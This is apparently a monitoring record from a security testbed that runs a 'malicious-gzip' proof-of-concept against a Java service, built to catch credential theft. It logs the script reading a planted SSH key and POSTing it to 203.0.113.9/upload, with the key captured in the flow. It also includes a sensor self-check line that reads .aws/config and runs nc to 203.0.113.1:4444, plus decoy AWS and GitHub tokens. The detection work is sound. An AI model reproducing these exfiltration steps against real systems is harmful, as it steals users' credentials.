@@ -1,0 +1,413 @@
+{
+  "schema_version": 2,
+  "run_id": "20261121T004121Z-tb-java-rocky-97bdc0",
+  "cve_id": "tb-java-rocky",
+  "poc_ref": "testbed:malicious-gzip",
+  "target_hosts": [
+    "10.89.0.3"
+  ],
+  "researcher_host": "10.89.0.5",
+  "service_binaries": [
+    "java"
+  ],
+  "listeners": [],
+  "canaries": {
+    "/pyre-canary/canary.txt": "PYRE-CANARY-853b38469cd21350",
+    "/app/data/secret.txt": "PYRE-CANARY-7926738ebd7f04a2"
+  },
+  "honeytokens": {
+    "ssh_private_key": "PYREHTJOK1OUqzfE7TXcuk3cfU",
+    "aws_access_key_id": "AKIA3XIS5Q9ZYQD064UP",
+    "aws_secret_access_key": "p+udLa5CJsJ4zBv6mH2sVJQoxjNXQpfg3J/o1BOz",
+    "github_token": "ghp_swrsqHBexxR7VzGOGQaI44Sf6UKlNuIIvoGu",
+    "github_token_env": "ghp_O5vjSWO3rjOEPBzSKoRrcxXAl4L5WzfVqsRZ",
+    "git_credentials": "ghp_PsZfo0Y7S8XLaBs5na1YUrvVMywesbZVykZh"
+  },
+  "honeytoken_paths": [
+    "/home/alice/.aws/config",
+    "/home/alice/.aws/credentials",
+    "/home/alice/.bash_history",
+    "/home/alice/.config/gh/hosts.yml",
+    "/home/alice/.git-credentials",
+    "/home/alice/.gitconfig",
+    "/home/alice/.ssh/id_rsa",
+    "/home/alice/.ssh/id_rsa.pub",
+    "/home/alice/.ssh/known_hosts"
+  ],
+  "researcher_workdir": "/work",
+  "lab_hosts": [
+    "10.89.0.2"
+  ],
+  "allowed_egress": [],
+  "target_fs_noise": [],
+  "researcher_fs_noise": [],
+  "sensor_check": {
+    "researcher_ok": true,
+    "target_ok": true,
+    "detail": "r_exec=✓, r_file=✓, r_conn=✓, t_exec=✓"
+  },
+  "events": [
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": 0.021,
+      "pid": 1613730,
+      "ppid": null,
+      "binary": "/usr/bin/python3",
+      "args": [
+        "/usr/bin/python3",
+        "poc.py",
+        "http://10.89.0.3:8080"
+      ],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2Nzc1NzgxMjE3NTY4MDoxNjEzNzMw"
+    },
+    {
+      "role": "researcher",
+      "kind": "file_open",
+      "ts": 0.158,
+      "pid": 1613730,
+      "ppid": null,
+      "binary": "/usr/bin/python3",
+      "args": [],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": "/home/alice/.ssh/id_rsa",
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2Nzc1NzgxMjE3NTY4MDoxNjEzNzMw"
+    },
+    {
+      "role": "researcher",
+      "kind": "connect",
+      "ts": 0.194,
+      "pid": 1613730,
+      "ppid": null,
+      "binary": "/usr/bin/python3",
+      "args": [],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": "203.0.113.9:80",
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2Nzc1NzgxMjE3NTY4MDoxNjEzNzMw"
+    },
+    {
+      "role": "researcher",
+      "kind": "flow",
+      "ts": 2.205,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": null,
+      "dst": "203.0.113.9:80",
+      "data": "POST /upload HTTP/1.1\r\nAccept-Encoding: identity\r\nContent-Length: 1360\r\nHost: 203.0.113.9\r\nUser-Agent: Python-urllib/3.12\r\nContent-Encoding: gzip\r\nContent-Type: application/octet-stream\r\nConnection: close\r\n\r\n\u001f�\b\u0000��\u0000k\u0002�uU�\u000e��\u0012���ӣ#�\u0014� �%�\u0002\u001d9��׿}��#���֌-���\u001b�\u0017e��a��HL[�i��������\u0004c�dП�E�(h���iO�\u001c۫<����G�i0���y_QG�Go��7����N�@\u0015-4\u001d�n�B?�m�\u0007���\u0013�\u001c\u0004g�+�_��*�\u000f��g_N~\u000e�1�4�%\u001c{��:2�E�\b��\u001e�5��[�\u0010�݃��\b+�\t4n4\u000f>U�Y��ʃFz�\u001ee���H�7���R0r�>����7\u0006p-\r[\u0013��P\u0007y,�F�\u0014&yfG~ӎJ�\u0012�\u0013L\u0013���\bm��R\u0010�k\u0015l���\u0011(tr\u0011�z:�q�4=\u0010�P\u0006�(�dR�F&��\u001c&2@,��c�[W\u001e�f�L��9f�$vS<�5Md\u001b1\u0003\u0012V�\u001eT��\"������}���n�p��0>�}xf~T����Ǫm�K\u000bK$2\bA��\r��4\u0000��\u0003����hCR��b�]2��-����q����\u000b�\u0015��\u001a����Bc�~�B���\u0005��\u001e�����:ApJ�0_��q�F���\u0013\u0011qN���\u0006����&+�\u0001�m˽�9l�����f`�±�R\u0007��ɥ��ϢO$��<jxE�\u0018�Fg\u0016c42�t���̒�\u0010���\u0018��s_�v\u0012�\tPD6y�l�#�̅��P���ç%_n�|�\n�x}}ى�q\u001e���\u001a\u001f\u001a����K*\u001b]����\u0003q��_�|�o#���\u0006�{\u0013Ֆ���G\u0014C\u001eѫ\u0016G�\r\u001d�\u001fVa�uƬzU\n�\u0015�Inվ�\b 8?\u0010�[u�r\t�Px�(З\u0010\f��\b�җJ�^�P\u0014F.��\t�\f\u001e�jM�5{\n\nH\u0005�\u0019+J\r@4\r��{@N�~R�\u0018�����l\"X��X�i�fQØ�٩Q\u0010�ǡ�G�r \t�|H�K]\u0000˪�w�_�j����\u0018��\u0018��p�Bw��b�Qaqw�r� ��)���U2\u001a��\u0010����\u001c h\n�J;�5�<e��]�\u0002�rz��\u0014~��ӏp.5(�T���R8�zo\u0007������\u000bY^T�\u0001\u0017� ްG��\u0019-W@�\u0015��pD>�L������\r$\u0013\u0004_�6��싀~Q\u001eK����}\u001a�\u0001�A�B��(R`��r��I�a\u001c�݁�4���Jy-���\u0018q�|C\u000f�\u0015*\u0017�V˞C�l�)\u0004`���\u001cf^�>��r�'Cg����^\u0013��ro\u0014X\u0003��Hw��[��x#�6�s�K�ƿ_K�;\u0002пڍ�s\"������?�q�o��\u0019-\u0007+��\u0013�]ި�st�>亰+����s�m��>\u0006�\u0000\u001dF6\u001a������YH��&\u0019J�B4�E\u0014��)L�^��^nZ[�\u001b!�=<�B�\\?����\u0000�T�%�H+���\u0010á�he�������u�DEbgP�)S!��\u001d\u0017�\u0006�.�w����E��@�wE�.nQP�O�+`�oK'Y��snm\f\u001a&߳+;\r�\u0011�������-����'(C\u001e�F\r\u0018���\u0006^�\u001av���\u0013�ml��\u001b�أ�\t��\rs:6涹�7]ì�s�������Ց�\u0012�\u0000b��u�AF\t��\\��I\u001dA\\��\u0017a�k�W�T���\u0001�x�\u001f��V�u�\u001b��\u001e���\u0006\u0000\u0000\n-----BEGIN OPENSSH PRIVATE KEY-----\nb3BlbnNzaC1rZXktdjEAUFlSRUhUSk9LMU9VcXpmRTdUWGN1azNjZlVORrvlqlLd+K2fLN\nLyI92M2yQ2v1cA7zXYD/0d96YV6eSzYKEmntyVdWDIzvHBOwcZVH438MKuQvdRk2W14tCU\nUjetVQpFXNlz1qswJFs+DFA4Ojz4ph7PhV/KE+OcvcU9P8slvcq80NYVrfBIY8vxxkmx83\nDkA0QpDDa/l/UC+KZFpYbedRZVjkoJXk5HSXpp+zcuG/tVxK9/7uLh0QaorU52/wDZBsUN\ndDWccv1BvJnJOgybpKisi1p3m3SBZO+3bQAeDB8tlgvctR+Bh34VPod7pGlpaq8LLGCjGd\nbCHZz2K4VfXDqg8zityyedqmMy+fSDavOMkRvUPevhUFKPGUCKkmeHrC5bI+//kqDnivzj\n3u7n3VVbP1Lnbg65fovHBXm+tcyjZVCHZEpI2ab6W+utTrEhC6djAUDcmx2aKRzmfIU16x\ngquZ70OkAYsp/0c9q0EgYmOx2Obs7g6lG1Gqbhik/nKjxhzA7hIj+ktteUYjvR+Di7mxHq\noDYolLcS00KpT9+zmdZMZFmeIoL4h9Y32sZwda3A1qEAXMZTdQHuY3V4bvohuMyxXtw5BP\n95dpUmqRuoDBqfPe0/hWUhvVAHVIjFeu3f9f6WVISZ/oqoSq5xjV/nZiEpxxHgjNG3C8ue\nah3NbVgiEaEto72sPt/IujZiQGtgYU5fneZAsLaZCR/vpVYhYgWSodh6hJ0WFcpIkKmkL5\nXwM/1mQimkDbCz94g1J/W5FOHw35J9NrhJU65nffOeH7XP+VB4XkKi7eiCwFJ+9XDwaJJi\n/AA0gbTv/SbTMc2Oo+uCAywmLR5XrIuvsqprQqGL3BvyACpjJ1RV4/im10gn75Q7z7RlcT\n3dhm+tJlVOiIwqcx8rOSFjOLVbDtrAliGK3Kvh3alxuIl11PQMfN8SLhI2X69Y1lAjgNwe\n5A91UgRYiL57wI1jqTSx+HgpzHrPFzmfVcMFwri+F29ZbK0JfSVKytv2CmNzkVO61r69fd\nxCS1UnuZANUOkDf/siGKsFfpvSGEY9PIOtctyxut+7b14r5kahIdW1+VfgvrdrT4PtMjSB\nQnLW/aTrJHXPGzJyGGw7qYaXVlv3EACeYoK9Uk/ciOoZDvqy/z/WFhT+LsQRqYCgkReu3F\nqq1iwnqEHUMVOTDsMd2qPAp3nisbJBleUoFCO4EIZNTsZUstjv81Ztq4qg4HRLE86rfESF\nm6kt9ie5e4Ruk/5lVw4qjTIWaePdAIXs7BVpADxUoK4qZykV/TT0TG72UKEqdUtXIKzOAB\nl37jL2NmSsCmuPfH5Pcbd2AEAJ5j+x5fHSS+c05GUZCqUePQtmNOY7UzEEk/rIizON30Un\nV9gUbSGAJRqjJRqa0YJBLgd38bjm99v6vE5h73wXhIcBh1ewUvxEkXGNGoygsTVNlZeLTG\naulfbsrTff9CJ5j6XCmWkAbdb2wqeQtB2YbWwlglL46cZ2zEfs8aZeCgetxRjzXgYE+QoL\nonckhnEIhjCtLKbw0bVkjR4E4j45uZYzXRWy0DN3oeRPsKyAi0CImDruk0JvEwgxl7JrY0\n1O+sQvPXd9FdFJxpuDHl55xZtEfYbNLeWHQKHgDsn49EU=\n-----END OPENSSH PRIVATE KEY-----\n",
+      "attrs": {},
+      "detail": "captured by gateway",
+      "raw_ref": "gateway"
+    }
+  ],
+  "baseline_events": [
+    {
+      "role": "target",
+      "kind": "exec",
+      "ts": -8.544,
+      "pid": 1613198,
+      "ppid": null,
+      "binary": "/usr/bin/java",
+      "args": [
+        "/usr/bin/java",
+        "-cp",
+        "/app",
+        "App"
+      ],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2Nzc0OTI0NzMyOTQ0NjoxNjEzMTk4"
+    },
+    {
+      "role": "target",
+      "kind": "file_open",
+      "ts": -8.505,
+      "pid": 1613198,
+      "ppid": null,
+      "binary": "/usr/bin/java",
+      "args": [],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": "/sys/fs/cgroup/cgroup.controllers",
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2Nzc0OTI0NzMyOTQ0NjoxNjEzMTk4"
+    },
+    {
+      "role": "target",
+      "kind": "file_open",
+      "ts": -8.502,
+      "pid": 1613198,
+      "ppid": null,
+      "binary": "/usr/bin/java",
+      "args": [],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": "/sys/fs/cgroup/cpu.max",
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2Nzc0OTI0NzMyOTQ0NjoxNjEzMTk4"
+    },
+    {
+      "role": "target",
+      "kind": "file_open",
+      "ts": -8.502,
+      "pid": 1613198,
+      "ppid": null,
+      "binary": "/usr/bin/java",
+      "args": [],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": "/sys/kernel/mm/hugepages",
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2Nzc0OTI0NzMyOTQ0NjoxNjEzMTk4"
+    },
+    {
+      "role": "target",
+      "kind": "file_open",
+      "ts": -8.502,
+      "pid": 1613198,
+      "ppid": null,
+      "binary": "/usr/bin/java",
+      "args": [],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": "/sys/kernel/mm/transparent_hugepage/enabled",
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2Nzc0OTI0NzMyOTQ0NjoxNjEzMTk4"
+    },
+    {
+      "role": "target",
+      "kind": "file_open",
+      "ts": -8.502,
+      "pid": 1613198,
+      "ppid": null,
+      "binary": "/usr/bin/java",
+      "args": [],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": "/sys/kernel/mm/transparent_hugepage/hpage_pmd_size",
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2Nzc0OTI0NzMyOTQ0NjoxNjEzMTk4"
+    },
+    {
+      "role": "target",
+      "kind": "file_open",
+      "ts": -8.501,
+      "pid": 1613198,
+      "ppid": null,
+      "binary": "/usr/bin/java",
+      "args": [],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": "/sys/fs/cgroup/memory.max",
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2Nzc0OTI0NzMyOTQ0NjoxNjEzMTk4"
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": -2.896,
+      "pid": 1613547,
+      "ppid": null,
+      "binary": "/usr/bin/sleep",
+      "args": [
+        "/usr/bin/sleep",
+        "infinity"
+      ],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2Nzc1NDg5NTAxNTg5OToxNjEzNTQ3"
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": -2.841,
+      "pid": 1613645,
+      "ppid": null,
+      "binary": "/usr/bin/sh",
+      "args": [
+        "/usr/bin/sh",
+        "-c",
+        ": pyre-sensor-r-d2d46ee2; cat /home/alice/.aws/config >/dev/null; nc -w 2 203.0.113.1 4444 </dev/null; true"
+      ],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {
+        "pyre_marker": true
+      },
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2Nzc1NDk1MDIxNTA4MToxNjEzNjQ1"
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": -2.826,
+      "pid": 1613654,
+      "ppid": null,
+      "binary": "/usr/bin/cat",
+      "args": [
+        "/usr/bin/cat",
+        "/home/alice/.aws/config"
+      ],
+      "ancestors": [
+        "/usr/bin/sh",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {
+        "pyre_marker": true
+      },
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2Nzc1NDk2NTM0MzAxNDoxNjEzNjU0"
+    },
+    {
+      "role": "researcher",
+      "kind": "file_open",
+      "ts": -2.813,
+      "pid": 1613654,
+      "ppid": null,
+      "binary": "/usr/bin/cat",
+      "args": [],
+      "ancestors": [
+        "/usr/bin/sh",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": "/home/alice/.aws/config",
+      "dst": null,
+      "data": null,
+      "attrs": {
+        "pyre_marker": true
+      },
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2Nzc1NDk2NTM0MzAxNDoxNjEzNjU0"
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": -2.811,
+      "pid": 1613655,
+      "ppid": null,
+      "binary": "/usr/bin/nc",
+      "args": [
+        "/usr/bin/nc",
+        "-w",
+        "2",
+        "203.0.113.1",
+        "4444"
+      ],
+      "ancestors": [
+        "/usr/bin/sh",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {
+        "pyre_marker": true
+      },
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2Nzc1NDk4MDc3MTI4OToxNjEzNjU1"
+    },
+    {
+      "role": "researcher",
+      "kind": "connect",
+      "ts": -2.793,
+      "pid": 1613655,
+      "ppid": null,
+      "binary": "/usr/bin/nc",
+      "args": [],
+      "ancestors": [
+        "/usr/bin/sh",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": "203.0.113.1:4444",
+      "data": null,
+      "attrs": {
+        "pyre_marker": true
+      },
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2Nzc1NDk4MDc3MTI4OToxNjEzNjU1"
+    },
+    {
+      "role": "researcher",
+      "kind": "flow",
+      "ts": -0.788,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": null,
+      "dst": "203.0.113.1:4444",
+      "data": "",
+      "attrs": {},
+      "detail": "captured by gateway",
+      "raw_ref": "gateway"
+    }
+  ],
+  "control": null
+}
